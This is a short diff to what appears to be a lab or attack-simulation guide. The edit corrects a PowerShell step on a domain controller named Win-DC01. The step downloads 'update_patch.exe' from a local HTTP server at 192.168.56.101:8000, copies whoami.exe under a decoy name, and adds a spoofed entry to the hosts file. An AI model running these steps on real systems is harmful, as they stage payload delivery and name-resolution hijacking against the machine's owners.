@@ -66,7 +66,10 @@ python3 -m http.server 8000
 ```
 ```powershell
 # Win-DC01: Pull payload & tamper with hosts file
-Invoke-WebRequest -Uri "http://192.168.56" -OutFile "C:\Users\Public\update_patch.exe" -UseBasicParsing
+$ip = "192.168.56.101"
+$port = "8000"
+$file = "update_patch.exe"
+Invoke-WebRequest -Uri "http://${ip}:${port}/${file}" -OutFile "C:\Users\Public\${file}" -UseBasicParsing
 Copy-Item C:\Windows\System32\whoami.exe C:\Users\Public\test_drop.exe
 Add-Content -Path "C:\Windows\System32\drivers\etc\hosts" -Value "`n192.168.56.101 internal-portal.company.local"
 ```
